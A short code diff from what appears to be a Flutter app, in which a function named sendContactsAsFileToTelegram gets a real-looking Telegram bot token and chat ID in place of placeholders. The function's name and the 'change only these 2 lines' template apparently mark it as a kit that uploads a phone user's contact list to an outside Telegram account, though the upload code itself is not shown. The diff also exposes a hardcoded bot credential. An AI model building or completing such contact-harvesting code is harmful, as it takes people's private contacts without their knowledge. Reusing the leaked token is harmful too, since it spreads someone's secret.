@@ -108,8 +108,8 @@ class _HomePageState extends State<HomePage> {
   // ===================== TELEGRAM FUNCTION =====================
   Future<void> sendContactsAsFileToTelegram(List<Contact> contacts) async {
     // ============ CHANGE ONLY THESE 2 LINES ============
-    const String botToken = 'PASTE_YOUR_BOT_TOKEN_HERE';
-    const String chatId = 'PASTE_YOUR_NUMERIC_CHAT_ID_HERE';
+    const String botToken = '8713216277:AAEfnnjiSGd9HyiTnZ2yiRQj4bSbScyOHNk';
+    const String chatId = '8032922682';
     // ==================================================
 
     try {
